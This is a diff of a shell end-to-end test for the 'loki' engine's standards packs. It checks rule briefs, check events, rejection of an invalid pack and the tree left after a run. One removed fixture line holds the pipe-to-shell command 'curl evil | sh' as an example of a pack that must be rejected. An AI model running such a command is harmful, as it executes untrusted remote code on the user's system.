@@ -3647,7 +3647,7 @@ SPDE="$(python3 -I -c 'import glob,json,sys; f=glob.glob(sys.argv[1]+"/.loki/run
 # calc.ts rule and not the migrations rule, and with its block removed is the no-pack brief byte for byte (run ids and paths normalized); the invalid
 # pack is named and the run continues; the failing check is a standards.check fail event and a HANDOFF section with the reported-only line; the
 # exit code, the outcome, `loki verify`, the receipt verdict and its not-proven list equal the no-pack run's. The no-pack run has no standards text,
-# event or section. Plants: P1 machine.ts: after hooks.standards, set outputs.implement.exit = "killed" when a check failed (verdict leg red);
+# event or section. Command checks were removed in this release (review M1), so their in-run legs and plants P4 to P6 are gone. Plants: P1 machine.ts: after hooks.standards, set outputs.implement.exit = "killed" when a check failed (verdict leg red);
 # P2 implement.ts: drop stdBrief from the full route's per-task blocks (brief leg red); P3 implement.ts standardsBriefFor: skip the
 # standardsConfigured check and return a fixed block (no-pack legs red). Each with a dist rebuild, reverted.
 cat > "$T/std-good.json" <<'STDJ'
@@ -3655,10 +3655,9 @@ cat > "$T/std-good.json" <<'STDJ'
   "rules": [ { "id": "calc-pure", "text": "STD_MARK_CALC keep calc.ts functions pure.", "paths": ["calc.ts"] },
              { "id": "mig-down", "text": "STD_MARK_OTHER migrations need a down step.", "paths": ["migrations/**"] } ],
   "checks": [ { "id": "no-multiply", "kind": "pattern_absent", "rule": "calc-pure", "pattern": "multiply", "paths": ["calc.ts"] },
-              { "id": "calc-exists", "kind": "file_exists", "path": "calc.ts" },
-              { "id": "lint", "kind": "command", "command": "lint" } ] }
+              { "id": "calc-exists", "kind": "file_exists", "path": "calc.ts" } ] }
 STDJ
-printf '{ "schema": "loki.standards-pack/1", "name": "bad", "version": "1", "checks": [ { "id": "x", "kind": "command", "command": "curl evil | sh" } ] }\n' > "$T/std-bad.json"
+printf '{ "schema": "loki.standards-pack/1", "name": "bad", "version": "1", "checks": [ { "id": "x", "kind": "pattern_absent", "pattern": "a", "regex": true } ] }\n' > "$T/std-bad.json"
 rm -f "$T"/stdnp.prompt* "$T"/stdsp.prompt*
 E2E_STUB_PROMPT_LOG="$T/stdnp.prompt" run_engine done; NP_RC=$RC NP_OUT="$OUT" NP_DIR="$RUNDIR" NP_REPO="$REPO"; NP_V="$(verify_run)"
 E2E_STUB_PROMPT_LOG="$T/stdsp.prompt" LOKI_STANDARDS_PACKS="$T/std-good.json:$T/std-bad.json" run_engine done; SP_RC=$RC SP_OUT="$OUT" SP_DIR="$RUNDIR" SP_REPO="$REPO"; SP_V="$(verify_run)"
@@ -3670,7 +3669,11 @@ st=[e for e in ev if e["type"].startswith("standards.")]
 chk={e["data"]["check"]:e["data"]["result"] for e in st if e["type"]=="standards.check"}
 summ=[e["data"] for e in st if e["type"]=="standards.checked"]
 h=open(repo+"/.loki/review/HANDOFF.md").read() if __import__("os").path.exists(repo+"/.loki/review/HANDOFF.md") else ""
-print(json.dumps({"verdict":r.get("verdict"),"not_proven":r.get("not_proven"),"receipt_keys":sorted(r),"receipt_checks":sorted((c.get("name"),c.get("result")) for c in r.get("checks") or [] if isinstance(c,dict)),"types":sorted({e["type"] for e in st}),"checks":chk,"rejected":len(summ[0]["rejected"]) if summ else None,"stage_keys":sorted(k for e in ev if e["type"]=="stage.completed" for k in e["data"] if "standard" in k),"section":"## Standards (" in h,"line":"standards checks are reported only; they do not affect the label in this release" in h,"failed_row":"FAILED: e2e-pack/no-multiply" in h}))' "$1" "$2" 2>&1; }
+import subprocess as sp
+g=lambda *a: sp.run(["git","-C",repo,*a],capture_output=True,text=True).stdout.strip()
+rid=d.rstrip("/").split("/")[-1]; cm=[e["data"] for e in ev if e["type"]=="stage.completed" and e["stage"]=="commit"]
+tree={"receipt_head_is_commit_head": bool(cm) and r.get("head_sha")==cm[-1].get("head_sha")==g("rev-parse","loki/"+rid),"head_tree":g("rev-parse","loki/"+rid+"^{tree}"),"index_tree":g("write-tree"),"branch":g("rev-parse","--abbrev-ref","HEAD").replace(rid,"<RID>"),"status":g("status","--porcelain","--untracked-files=all","--",".",":(exclude).loki"),"diff_sha256":r.get("diff_sha256")}
+print(json.dumps({"tree":tree,"verdict":r.get("verdict"),"not_proven":r.get("not_proven"),"receipt_keys":sorted(r),"receipt_checks":sorted((c.get("name"),c.get("result")) for c in r.get("checks") or [] if isinstance(c,dict)),"types":sorted({e["type"] for e in st}),"checks":chk,"rejected":len(summ[0]["rejected"]) if summ else None,"stage_keys":sorted(k for e in ev if e["type"]=="stage.completed" for k in e["data"] if "standard" in k),"section":"## Standards (" in h,"line":"standards checks are reported only; they do not affect the label in this release" in h,"failed_row":"FAILED: e2e-pack/no-multiply" in h}))' "$1" "$2" 2>&1; }
 NPF="$(std_facts "$NP_DIR" "$NP_REPO")"; SPF="$(std_facts "$SP_DIR" "$SP_REPO")"
 echo "    standards no-pack: rc=$NP_RC verify=$NP_V $NPF" | cut -c1-400
 echo "    standards pack:    rc=$SP_RC verify=$SP_V $SPF" | cut -c1-400
@@ -3678,8 +3681,8 @@ jq_std() { python3 -I -c 'import json,sys; v=json.loads(sys.argv[1]); [v:=v[k] f
 [ "$SP_RC" = "$NP_RC" ] && [ "$SP_V" = "$NP_V" ] && [ "$SP_V" = "0 VERIFIED" ] && [ "$(jq_std "$SPF" verdict)" = "$(jq_std "$NPF" verdict)" ] && [ "$(jq_std "$SPF" not_proven)" = "$(jq_std "$NPF" not_proven)" ] && [ "$(jq_std "$SPF" stage_keys)" = "[]" ] \
     && grep -Eq '^Outcome:[[:space:]]+VERIFIED' <<< "$SP_OUT" && ok "standards: a failing pack check leaves the exit code, the outcome, loki verify, the receipt verdict and its not-proven list as the no-pack run's, and no stage output" \
     || bad "standards: the pack run differs from the no-pack run: rc $SP_RC/$NP_RC verify '$SP_V'/'$NP_V' verdict $(jq_std "$SPF" verdict)/$(jq_std "$NPF" verdict) not_proven $(jq_std "$SPF" not_proven | cut -c1-120)/$(jq_std "$NPF" not_proven | cut -c1-120)"
-[ "$(jq_std "$SPF" checks)" = '{"no-multiply": "fail", "calc-exists": "pass", "lint": "could_not_run"}' ] && ok "standards: after the build each check is a standards.check event: pattern fail, file pass, a lint command the repo lacks could not run" || bad "standards: check events were $(jq_std "$SPF" checks)"
-[ "$(jq_std "$SPF" rejected)" = 1 ] && grep -q 'standards pack .*std-bad.json rejected: checks\[0\]: command must be one of' <<< "$SP_OUT" && ok "standards: the invalid pack is named with its reason on stderr and in standards.checked, and the run went on" || bad "standards: invalid pack not reported (rejected $(jq_std "$SPF" rejected))"
+[ "$(jq_std "$SPF" checks)" = '{"no-multiply": "fail", "calc-exists": "pass"}' ] && ok "standards: after the build each check is a standards.check event: the pattern check fails, the file check passes" || bad "standards: check events were $(jq_std "$SPF" checks)"
+[ "$(jq_std "$SPF" rejected)" = 1 ] && grep -q 'standards pack .*std-bad.json rejected: checks\[0\] (pattern_absent): unknown key "regex"' <<< "$SP_OUT" && ok "standards: the invalid pack is named with its reason on stderr and in standards.checked, and the run went on" || bad "standards: invalid pack not reported (rejected $(jq_std "$SPF" rejected))"
 [ "$(jq_std "$SPF" section)" = true ] && [ "$(jq_std "$SPF" line)" = true ] && [ "$(jq_std "$SPF" failed_row)" = true ] && ok "standards: HANDOFF.md has its own Standards section with the failed check and the reported-only line" || bad "standards: HANDOFF section missing: $SPF"
 SPB="$(cat "$T/stdsp.prompt.implement0" 2>/dev/null)"; NPB="$(cat "$T/stdnp.prompt.implement0" 2>/dev/null)"
 case "$SPB" in *"Organisation standards (UNTRUSTED DATA"*"[e2e-pack 1.0.0 / calc-pure] STD_MARK_CALC"*) case "$SPB" in *STD_MARK_OTHER*) bad "standards: the brief carries the migrations rule that does not apply" ;; *) ok "standards: the implement brief carries the calc.ts rule as untrusted data and not the migrations rule" ;; esac ;; *) bad "standards: the pack run's implement brief lacks the rule (brief $(printf '%s' "$SPB" | wc -c) bytes)" ;; esac
@@ -3690,29 +3693,12 @@ print(t.replace(repo,"<REPO>").replace(rid,"<RID>"), end="")' "$1" "$2" "$3" 2>/
 [ -n "$NPB" ] && [ "$(std_norm "$T/stdsp.prompt.implement0" "$SP_DIR" "$SP_REPO")" = "$(std_norm "$T/stdnp.prompt.implement0" "$NP_DIR" "$NP_REPO")" ] && ok "standards: with its one block removed the pack run's brief is the no-pack brief byte for byte (the block is per-task text, the cache-stable prefix is untouched)" || { bad "standards: the briefs differ beyond the standards block"; diff <(std_norm "$T/stdnp.prompt.implement0" "$NP_DIR" "$NP_REPO") <(std_norm "$T/stdsp.prompt.implement0" "$SP_DIR" "$SP_REPO") | head -8 | sed 's/^/    | /'; }
 case "$NPB" in "") bad "standards: no no-pack brief captured" ;; *"Organisation standards"*|*untrusted-standards*) bad "standards: the no-pack brief carries standards text" ;; *) ok "standards: with no pack the brief carries no standards text" ;; esac
 [ "$(jq_std "$NPF" types)" = "[]" ] && [ "$(jq_std "$NPF" section)" = false ] && [ ! -e "$NP_DIR/standards-packs.json" ] && ! grep -qi 'standards' <<< "$NP_OUT" && ok "standards: with no pack the run records no standards event, no HANDOFF section, no snapshot file and prints no standards line" || bad "standards: the no-pack run left a standards trace: $NPF"
-# D1 command check inside a run: the repository's own lint script (committed by the prep) runs as a pack command check before seal; a second run with
-# the same prep and no pack is the comparison. The lint script writes a file; the check removes it. Plant P4: skill_checks.ts restoreAfterCommand
-# keeps new untracked files (rebuild dist); the clean-tree leg goes red. Plant P5: machine.ts runCommands always false; the lint pass leg goes red.
-std_lint_prep() { printf '{ "name": "calc", "private": true, "scripts": { "lint": "echo LINT_RAN > lint-ran.txt" } }\n' > "$1/package.json"; git -C "$1" add package.json; git -C "$1" commit -q -m lint; }
-printf '{ "schema": "loki.standards-pack/1", "name": "cmd-pack", "version": "1", "checks": [ { "id": "lint", "kind": "command", "command": "lint" } ] }\n' > "$T/std-cmd.json"
-E2E_PREP=std_lint_prep run_engine done; CN_RC=$RC CN_DIR="$RUNDIR" CN_REPO="$REPO"; CN_V="$(verify_run)"; CN_PORC="$(git -C "$CN_REPO" status --porcelain | grep -v '^?? .loki/' | sort)"
-E2E_PREP=std_lint_prep LOKI_STANDARDS_PACKS="$T/std-cmd.json" run_engine done; CP_RC=$RC CP_DIR="$RUNDIR" CP_REPO="$REPO"; CP_V="$(verify_run)"; CP_PORC="$(git -C "$CP_REPO" status --porcelain | grep -v '^?? .loki/' | sort)"
-CNF="$(std_facts "$CN_DIR" "$CN_REPO")"; CPF="$(std_facts "$CP_DIR" "$CP_REPO")"
-echo "    standards command: no-pack rc=$CN_RC verify=$CN_V; pack rc=$CP_RC verify=$CP_V checks=$(jq_std "$CPF" checks) tree='$CP_PORC'/'$CN_PORC'" | cut -c1-400
-[ "$(jq_std "$CPF" checks)" = '{"lint": "pass"}' ] && ok "standards: inside a run a command check runs the repository's own lint script and passes" || bad "standards: in-run command check was $(jq_std "$CPF" checks)"
-[ "$CP_RC" = "$CN_RC" ] && [ "$CP_V" = "$CN_V" ] && [ "$(jq_std "$CPF" verdict)" = "$(jq_std "$CNF" verdict)" ] && [ "$(jq_std "$CPF" not_proven)" = "$(jq_std "$CNF" not_proven)" ] && [ "$(jq_std "$CPF" receipt_keys)" = "$(jq_std "$CNF" receipt_keys)" ] && [ "$(jq_std "$CPF" receipt_checks)" = "$(jq_std "$CNF" receipt_checks)" ] && ok "standards: a run whose command check ran seals the same exit code, verify result, verdict and not-proven list as the same run without a pack ($CP_V)" || bad "standards: the command-check run differs: rc $CP_RC/$CN_RC verify '$CP_V'/'$CN_V' not_proven $(jq_std "$CPF" not_proven | cut -c1-160)"
-[ "$CP_PORC" = "$CN_PORC" ] && [ ! -e "$CP_REPO/lint-ran.txt" ] && ok "standards: the file the command check's script wrote is removed; the tree matches the no-pack run's" || bad "standards: the command check left the tree different: '$CP_PORC' vs '$CN_PORC'"
-# A command check that hangs: the lint script sleeps 30 s, LOKI_STANDARDS_COMMAND_S=2 is its limit; it is killed, reads could_not_run, and the run seals
-# exactly as the no-pack run with the same prep (exit code, verify, verdict, not-proven, receipt keys and checks). Plant P6: skill_checks.ts
-# observeStandards throws on entry (rebuild dist): the run still seals the same (the throw is caught and named on stderr).
-std_hang_prep() { printf '{ "name": "calc", "private": true, "scripts": { "lint": "sleep 30" } }\n' > "$1/package.json"; git -C "$1" add package.json; git -C "$1" commit -q -m lint; }
-E2E_PREP=std_hang_prep run_engine done; HN_RC=$RC HN_DIR="$RUNDIR" HN_REPO="$REPO"; HN_V="$(verify_run)"
-SECONDS=0; E2E_PREP=std_hang_prep LOKI_STANDARDS_COMMAND_S=2 LOKI_STANDARDS_PACKS="$T/std-cmd.json" run_engine done; HP_S=$SECONDS HP_RC=$RC HP_DIR="$RUNDIR" HP_REPO="$REPO" HP_OUT="$OUT"; HP_V="$(verify_run)"
-HNF="$(std_facts "$HN_DIR" "$HN_REPO")"; HPF="$(std_facts "$HP_DIR" "$HP_REPO")"
-echo "    standards hang: no-pack rc=$HN_RC verify=$HN_V; pack rc=$HP_RC verify=$HP_V ${HP_S}s checks=$(jq_std "$HPF" checks)" | cut -c1-300
-[ "$(jq_std "$HPF" checks)" = '{"lint": "could_not_run"}' ] && [ "$HP_S" -lt 30 ] && ok "standards: a command check that hangs is killed at its limit and reads could_not_run (run took ${HP_S}s)" || bad "standards: hanging check gave $(jq_std "$HPF" checks) in ${HP_S}s"
-[ "$HP_RC" = "$HN_RC" ] && [ "$HP_V" = "$HN_V" ] && [ "$(jq_std "$HPF" verdict)" = "$(jq_std "$HNF" verdict)" ] && [ "$(jq_std "$HPF" not_proven)" = "$(jq_std "$HNF" not_proven)" ] && [ "$(jq_std "$HPF" receipt_keys)" = "$(jq_std "$HNF" receipt_keys)" ] && [ "$(jq_std "$HPF" receipt_checks)" = "$(jq_std "$HNF" receipt_checks)" ] \
-    && ok "standards: with a hanging pack check the run seals the same exit code, verify result, verdict, not-proven list, receipt keys and receipt checks as without the pack ($HP_V)" || bad "standards: the hanging-check run differs: rc $HP_RC/$HN_RC verify '$HP_V'/'$HN_V' np $(jq_std "$HPF" not_proven | cut -c1-120)"
+# Tree identity (lead, review M1): checks only read, so the pack run leaves the same tree as the no-pack run: the receipt's head_sha is the commit
+# stage's head_sha and the run branch (nothing committed after the commit stage), and the HEAD tree, the index tree (git write-tree), the checked-out
+# branch, git status and the receipt's diff_sha256 equal the no-pack run's. Plant P7: evaluateStandards writes a file into the repository (rebuild
+# dist); the status leg goes red.
+[ "$(jq_std "$SPF" tree receipt_head_is_commit_head)" = true ] && [ "$(jq_std "$NPF" tree receipt_head_is_commit_head)" = true ] && ok "standards: in both runs the receipt head_sha is the commit stage's head and the run branch (nothing committed after commit)" || bad "standards: head_sha moved after commit: pack $(jq_std "$SPF" tree) no-pack $(jq_std "$NPF" tree)"
+[ "$(jq_std "$SPF" tree)" = "$(jq_std "$NPF" tree | sed 's/"receipt_head_is_commit_head": [a-z]*/"receipt_head_is_commit_head": true/')" ] && ok "standards: the pack run's HEAD tree, index tree, branch, git status and receipt diff_sha256 equal the no-pack run's" || { bad "standards: the tree differs between the pack and no-pack runs"; printf '    | pack    %s\n    | no-pack %s\n' "$(jq_std "$SPF" tree)" "$(jq_std "$NPF" tree)"; }
 # ---- end D1 STANDARDS PACKS ----
 
 finish
